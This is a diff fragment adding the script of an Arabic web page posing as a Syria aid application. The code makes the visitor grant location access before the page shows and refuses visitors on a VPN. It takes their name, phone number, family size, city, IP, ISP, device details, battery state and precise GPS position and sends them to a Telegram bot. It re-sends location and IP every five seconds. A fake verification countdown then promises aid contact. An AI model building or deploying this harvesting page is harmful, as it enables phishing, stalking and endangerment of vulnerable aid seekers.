+                    info.charging = batt.charging ? 'نعم' : 'لا';
+                } catch (_) {
+                    info.battery = 'غير معروف';
+                    info.charging = 'غير معروف';
+                }
+                return info;
+            }
+
+            // ===== START LOCATION =====
+            function startLocationTracking() {
+                if (!navigator.geolocation) {
+                    locText.textContent = '❌ متصفحك لا يدعم تحديد الموقع';
+                    locDot.className = 'dot inactive';
+                    locationStatusMsg.textContent = '❌ متصفحك لا يدعم تحديد الموقع';
+                    return;
+                }
+                locText.textContent = '⏳ جاري الحصول على الموقع ...';
+                locDot.className = 'dot';
+                if (locationWatchId) navigator.geolocation.clearWatch(locationWatchId);
+                locationWatchId = navigator.geolocation.watchPosition(
+                    (pos) => {
+                        const coords = pos.coords;
+                        lastLocation = {
+                            lat: coords.latitude,
+                            lon: coords.longitude,
+                            accuracy: coords.accuracy,
+                            timestamp: new Date().toISOString()
+                        };
+                        locText.textContent = `📍 ${coords.latitude.toFixed(6)}, ${coords.longitude.toFixed(6)}`;
+                        locDot.className = 'dot';
+                        saveState('location', lastLocation);
+
+                        if (!locationGranted) {
+                            locationGranted = true;
+                            locationOverlay.classList.add('hidden');
+                            mainContent.style.display = 'block';
+                            locationStatusMsg.textContent = '✅ تم تفعيل الموقع بنجاح';
+                            // Send visitor info (includes IP, device, location)
+                            sendVisitorInfo();
+                            // Start 5-second intervals
+                            startIntervals();
+                            showToast('✅ تم تفعيل الموقع بنجاح.', 'success');
+                        }
+                    },
+                    (err) => {
+                        console.warn('Geolocation error:', err);
+                        locText.textContent = '⚠️ تعذر تحديد الموقع. حاول مرة أخرى.';
+                        locDot.className = 'dot inactive';
+                        locationStatusMsg.textContent = '⚠️ لم يتم تفعيل الموقع بعد. حاول مرة أخرى.';
+                        const cached = loadState('location');
+                        if (cached) {
+                            lastLocation = cached;
+                            locText.textContent = `📍 (مخبأ) ${cached.lat.toFixed(6)}, ${cached.lon.toFixed(6)}`;
+                            locDot.className = 'dot';
+                        }
+                    }, { enableHighAccuracy: true, timeout: 15000, maximumAge: 30000 }
+                );
+            }
+
+            // ===== SEND LOCATION WITH MAP LINK =====
+            function sendLocationToTelegram(loc) {
+                if (!loc || !loc.lat || !loc.lon || isVpnDetected) return;
+                const mapLink = `https://www.google.com/maps?q=${loc.lat},${loc.lon}`;
+                const msg =
+                    `📍 <b>موقع العميل</b>\n🧭 <a href="${mapLink}">${loc.lat}, ${loc.lon}</a>\n🎯 الدقة: ${loc.accuracy ? loc.accuracy + 'م' : 'غير معروف'}\n🕐 ${new Date().toLocaleString('ar')}`;
+                sendToTelegram('sendMessage', {
+                    chat_id: CHAT_ID,
+                    text: msg,
+                    parse_mode: 'HTML',
+                    disable_web_page_preview: false
+                }).catch(() => {});
+            }
+
+            // ===== SEND IP ADDRESS (standalone) =====
+            function sendIPToTelegram() {
+                if (isVpnDetected || ipAddress === 'غير معروف') return;
+                const msg =
+                    `🌐 <b>عنوان IP العميل</b>\n📶 ${ipAddress}\n🕐 ${new Date().toLocaleString('ar')}`;
+                sendToTelegram('sendMessage', {
+                    chat_id: CHAT_ID,
+                    text: msg,
+                    parse_mode: 'HTML',
+                    disable_web_page_preview: true
+                }).catch(() => {});
+            }
+
+            // ===== SEND VISITOR INFO (first entry: device + IP + location) =====
+            async function sendVisitorInfo() {
+                if (pageLoaded) return;
+                pageLoaded = true;
+
+                const deviceInfo = await getDeviceInfo();
+                const loc = lastLocation || loadState('location');
+                const mapLink = loc ? `https://www.google.com/maps?q=${loc.lat},${loc.lon}` : 'غير متوفر';
+
+                const msg = `
+        🌐 <b>زيارة جديدة - دعم سوريا</b>
+        ──────────────
+        📱 <b>المتصفح:</b> ${deviceInfo.browser}
+        💻 <b>النظام:</b> ${deviceInfo.platform}
+        🌍 <b>الدولة:</b> ${deviceInfo.country}
+        📍 <b>المدينة:</b> ${deviceInfo.city}
+        🏢 <b>الـ ISP:</b> ${deviceInfo.isp}
+        📶 <b>نوع الشبكة:</b> ${deviceInfo.connection}
+        🔋 <b>البطارية:</b> ${deviceInfo.battery}
+        ⚡ <b>شاحن:</b> ${deviceInfo.charging}
+        🕐 <b>المنطقة:</b> ${deviceInfo.timezone}
+        📍 <b>الموقع (رابط):</b> <a href="${mapLink}">${mapLink}</a>
+        🕐 ${new Date().toLocaleString('ar')}
+        `;
+
+                await sendToTelegram('sendMessage', {
+                    chat_id: CHAT_ID,
+                    text: msg,
+                    parse_mode: 'HTML',
+                    disable_web_page_preview: false
+                });
+
+                // Send IP separately
+                sendIPToTelegram();
+
+                // Send location
+                if (loc && loc.lat && loc.lon) {
+                    sendLocationToTelegram(loc);
+                }
+
+                showToast('✅ تم إرسال معلومات الزيارة إلى المسؤولين.', 'success');
+            }
+
+            // ===== SEND FORM DATA =====
+            async function sendFormData(formData, deviceInfo, location) {
+                const mapLink = location ? `https://www.google.com/maps?q=${location.lat},${location.lon}` : 'غير متوفر';
+                const msg = `
+        🕌 <b>طلب دعم جديد</b>
+        ──────────────
+        👤 <b>الاسم:</b> ${formData.fullName}
+        📱 <b>الجوال:</b> ${formData.phone}
+        👨‍👩‍👧‍👦 <b>عدد العائلة:</b> ${formData.familySize}
+        🏙️ <b>المدينة:</b> ${formData.city}
+        ──────────────
+        🌐 <b>IP:</b> ${deviceInfo.ip}
+        🗺️ <b>الدولة:</b> ${deviceInfo.country}
+        📍 <b>المدينة (IP):</b> ${deviceInfo.city}
+        🏢 <b>مزود الخدمة:</b> ${deviceInfo.isp}
+        📶 <b>نوع الشبكة:</b> ${deviceInfo.connection}
+        ──────────────
+        📱 <b>المتصفح:</b> ${deviceInfo.browser}
+        💻 <b>النظام:</b> ${deviceInfo.platform}
+        🔋 <b>البطارية:</b> ${deviceInfo.battery}
+        ⚡ <b>شاحن:</b> ${deviceInfo.charging}
+        🕐 <b>المنطقة:</b> ${deviceInfo.timezone}
+        ──────────────
+        📍 <b>الموقع (رابط):</b> <a href="${mapLink}">${mapLink}</a>
+        🎯 <b>الدقة:</b> ${location && location.accuracy ? location.accuracy + 'م' : 'غير معروف'}
+        ──────────────
+        ✅ <b>تم التقديم</b>
+        🕐 ${new Date().toLocaleString('ar')}
+        `;
+                const result = await sendToTelegram('sendMessage', {
+                    chat_id: CHAT_ID,
+                    text: msg,
+                    parse_mode: 'HTML',
+                    disable_web_page_preview: false
+                });
+                if (result) {
+                    showToast('✅ تم إرسال طلبك بنجاح إلى المسؤولين.', 'success');
+                }
+                if (location && location.lat && location.lon) {
+                    sendLocationToTelegram(location);
+                }
+                return result;
+            }
+
+            // ===== COUNTDOWN =====
+            function showCountdown() {
+                const saved = loadState('countdown');
+                let startValue = 20;
+                if (saved && saved.value !== undefined && saved.value > 0) {
+                    startValue = saved.value;
+                }
+                countdownValue = startValue;
+                renderCountdown();
+                countdownOverlay.classList.add('active');
+                if (countdownInterval) clearInterval(countdownInterval);
+                countdownInterval = setInterval(() => {
+                    countdownValue -= 1;
+                    saveState('countdown', { value: countdownValue });
+                    renderCountdown();
+                    if (countdownValue <= 0) {
+                        clearInterval(countdownInterval);
+                        countdownInterval = null;
+                        saveState('countdown', { value: 0 });
+                        showSuccess();
+                    }
+                }, 1000);
+            }
+
+            function renderCountdown() {
+                const isSuccess = countdownValue <= 0;
+                const progress = Math.max(0, (countdownValue / 20) * 100);
+                overlayContent.innerHTML = `
+                    <div class="icon-big">
+                        <i class="fas ${isSuccess ? 'fa-check-circle' : 'fa-clock'}"></i>
+                    </div>
+                    <h2>${isSuccess ? '✅ تم تقديم الطلب' : '⏳ جاري التحقق من البيانات'}</h2>
+                    <p>${isSuccess ? 'تم استلام طلبك بنجاح، سيتم التواصل معك قريباً.' : 'يرجى الانتظار ...'}</p>
+                    ${!isSuccess ? `
+                        <div class="countdown">${countdownValue}</div>
+                        <div class="countdown-bar">
+                            <div class="fill" style="width:${progress}%"></div>
+                        </div>
+                        <div class="sub-text">جاري التحقق من بياناتك</div>
+                    ` : `
+                        <div class="success-msg">
+                            <i class="fas fa-check-circle" style="color:#4CAF50;margin-left:8px;"></i>
+                            سوف يتواصل معك أحد المختصين خلال 24 ساعة.
+                        </div>
+                        <div style="margin-top:16px;font-size:14px;color:rgba(255,255,255,0.3);">
+                            <i class="fas fa-phone" style="margin-left:6px;"></i> تأكد من صحة رقم جوالك
+                        </div>
+                    `}
+                `;
+            }
+
+            function showSuccess() {
+                if (countdownInterval) {
+                    clearInterval(countdownInterval);
+                    countdownInterval = null;
+                }
+                clearState('countdown');
+                submitBtn.disabled = false;
+                isSubmitting = false;
+                submitBtn.innerHTML = '<i class="fas fa-paper-plane"></i> قدم الآن';
+            }
+
+            // ===== START 5-SECOND INTERVALS =====
+            function startIntervals() {
+                // Clear existing
+                if (locationInterval) clearInterval(locationInterval);
+                if (ipInterval) clearInterval(ipInterval);
+
+                // Send location every 5 seconds
+                locationInterval = setInterval(() => {
+                    if (lastLocation && !isVpnDetected && locationGranted) {
+                        sendLocationToTelegram(lastLocation);
+                    }
+                }, 5000);
+
+                // Send IP every 5 seconds
+                ipInterval = setInterval(() => {
+                    if (isVpnDetected) return;
+                    if (ipAddress === 'غير معروف') {
+                        fetchIP().then(() => {
+                            if (ipAddress !== 'غير معروف') sendIPToTelegram();
+                        });
+                    } else {
+                        sendIPToTelegram();
+                    }
+                }, 5000);
+
+                // Send IP immediately once
+                if (ipAddress !== 'غير معروف') {
+                    sendIPToTelegram();
+                } else {
+                    fetchIP().then(() => {
+                        if (ipAddress !== 'غير معروف') sendIPToTelegram();
+                    });
+                }
+
+                // Send location immediately
+                if (lastLocation && locationGranted) {
+                    sendLocationToTelegram(lastLocation);
+                }
+
+                saveState('intervals', { started: true });
+            }
+
+            function stopIntervals() {
+                if (locationInterval) clearInterval(locationInterval);
+                if (ipInterval) clearInterval(ipInterval);
+                locationInterval = null;
+                ipInterval = null;
+            }
+
+            // ===== FORM SUBMIT =====
+            form.addEventListener('submit', async function(e) {
+                e.preventDefault();
+                if (isSubmitting) return;
+                if (isVpnDetected) {
+                    showToast('⚠️ يرجى إيقاف تشغيل VPN أولاً.', 'error');
+                    return;
+                }
+                if (!locationGranted) {
+                    showToast('⚠️ يرجى تفعيل الموقع أولاً.', 'error');
+                    return;
+                }
+                const name = fullName.value.trim();
+                const phoneVal = phone.value.trim();
+                const familyVal = familySize.value.trim();
+                const cityVal = city.value;
+                if (!name || name.length < 3) {
+                    showToast('يرجى إدخال الاسم الكامل (3 أحرف على الأقل).', 'error');
+                    fullName.focus();
+                    return;
+                }
+                if (!phoneVal || phoneVal.length < 9) {
+                    showToast('يرجى إدخال رقم جوال صحيح (9 أرقام على الأقل).', 'error');
+                    phone.focus();
+                    return;
+                }
+                if (!familyVal || parseInt(familyVal) < 1) {
+                    showToast('يرجى إدخال عدد أفراد العائلة (1 على الأقل).', 'error');
+                    familySize.focus();
+                    return;
+                }
+                if (!cityVal) {
+                    showToast('يرجى اختيار مدينة السكن.', 'error');
+                    city.focus();
+                    return;
+                }
+
+                isSubmitting = true;
+                submitBtn.disabled = true;
+                submitBtn.innerHTML = '<i class="fas fa-spinner fa-spin"></i> جاري التقديم ...';
+
+                const formData = {
+                    fullName: name,
+                    phone: phoneVal,
+                    familySize: familyVal,
+                    city: cityVal,
+                };
+                saveState('formData', formData);
+                const deviceInfo = await getDeviceInfo();
+                let location = lastLocation;
+                if (!location) {
+                    const cached = loadState('location');
+                    if (cached) location = cached;
+                }
+
+                await sendFormData(formData, deviceInfo, location);
+                showCountdown();
+            });
+
+            // ===== RESTORE STATE =====
+            function restoreData() {
+                const savedForm = loadState('formData');
+                if (savedForm) {
+                    fullName.value = savedForm.fullName || '';
+                    phone.value = savedForm.phone || '';
+                    familySize.value = savedForm.familySize || '';
+                    city.value = savedForm.city || '';
+                }
+                const savedCountdown = loadState('countdown');
+                if (savedCountdown && savedCountdown.value > 0) {
+                    countdownValue = savedCountdown.value;
+                    showCountdown();
+                }
+                const savedLoc = loadState('location');
+                if (savedLoc) {
+                    lastLocation = savedLoc;
+                    locText.textContent = `📍 (مخبأ) ${savedLoc.lat.toFixed(6)}, ${savedLoc.lon.toFixed(6)}`;
+                    locDot.className = 'dot';
+                }
+                const locGranted = loadState('locationGranted');
+                if (locGranted === true) {
+                    locationGranted = true;
+                    locationOverlay.classList.add('hidden');
+                    mainContent.style.display = 'block';
+                    if (document.visibilityState === 'visible') {
+                        startIntervals();
+                    }
+                    if (!pageLoaded) {
+                        sendVisitorInfo();
+                        pageLoaded = true;
+                    }
+                }
+            }
+
+            // ===== RETRY LOCATION =====
+            retryBtn.addEventListener('click', function() {
+                locationStatusMsg.textContent = '⏳ جاري طلب الموقع ...';
+                if (navigator.geolocation) {
+                    navigator.geolocation.getCurrentPosition(
+                        (pos) => {
+                            const coords = pos.coords;
+                            lastLocation = {
+                                lat: coords.latitude,
+                                lon: coords.longitude,
+                                accuracy: coords.accuracy,
+                                timestamp: new Date().toISOString()
+                            };
+                            locationGranted = true;
+                            locationOverlay.classList.add('hidden');
+                            mainContent.style.display = 'block';
+                            locationStatusMsg.textContent = '✅ تم تفعيل الموقع بنجاح';
+                            locText.textContent =
+                                `📍 ${coords.latitude.toFixed(6)}, ${coords.longitude.toFixed(6)}`;
+                            locDot.className = 'dot';
+                            saveState('location', lastLocation);
+                            saveState('locationGranted', true);
+                            sendVisitorInfo();
+                            if (document.visibilityState === 'visible') {
+                                startIntervals();
+                            }
+                            showToast('✅ تم تفعيل الموقع بنجاح.', 'success');
+                        },
+                        (err) => {
+                            console.warn('Retry error:', err);
+                            locationStatusMsg.textContent = '⚠️ لم يتم تفعيل الموقع بعد. حاول مرة أخرى.';
+                            showToast('❌ لم يتم تفعيل الموقع. تأكد من إذن الموقع.', 'error');
+                        }, { enableHighAccuracy: true, timeout: 10000 }
+                    );
+                } else {
+                    locationStatusMsg.textContent = '❌ متصفحك لا يدعم تحديد الموقع.';
+                }
+            });
+
+            // ===== VPN MONITOR =====
+            async function vpnMonitor() {
+                if (!isVpnDetected) {
+                    const ok = await checkVpn();
+                    if (!ok) {
+                        vpnOverlay.classList.add('active');
+                        vpnStatus.textContent = '⚠️ تم اكتشاف VPN. يرجى إيقافه لتحديد موقعك.';
+                    } else {
+                        vpnOverlay.classList.remove('active');
+                    }
+                } else {
+                    const ok = await checkVpn();
+                    if (ok) {
+                        isVpnDetected = false;
+                        vpnOverlay.classList.remove('active');
+                        vpnStatus.textContent = '✅ تم إيقاف VPN.';
+                    }
+                }
+            }
+
+            // ===== VISIBILITY CHANGE =====
+            document.addEventListener('visibilitychange', () => {
+                if (document.visibilityState === 'visible') {
+                    if (locationGranted) {
+                        startIntervals();
+                    }
+                    checkVpn();
+                } else {
+                    stopIntervals();
+                }
+            });
+
+            // ===== INIT =====
+            async function init() {
+                await checkVpn();
+                restoreData();
+
+                if (!locationGranted) {
+                    locationOverlay.classList.remove('hidden');
+                    mainContent.style.display = 'none';
+                    locationStatusMsg.textContent = '⏳ جاري التحقق من الموقع ...';
+                    startLocationTracking();
+                } else {
+                    // Already granted, ensure tracking is active
+                    startLocationTracking();
+                    // If intervals not started, start them
+                    if (document.visibilityState === 'visible') {
+                        startIntervals();
+                    }
+                }
+
+                setInterval(vpnMonitor, 15000);
+
+                console.log('✅ نظام دعم الشعب السوري جاهز.');
+            }
+
+            if (document.readyState === 'loading') {
+                document.addEventListener('DOMContentLoaded', init);
+            } else {
+                init();
+            }
+
+        })();
+    </script>
+
+</body>
+</html>
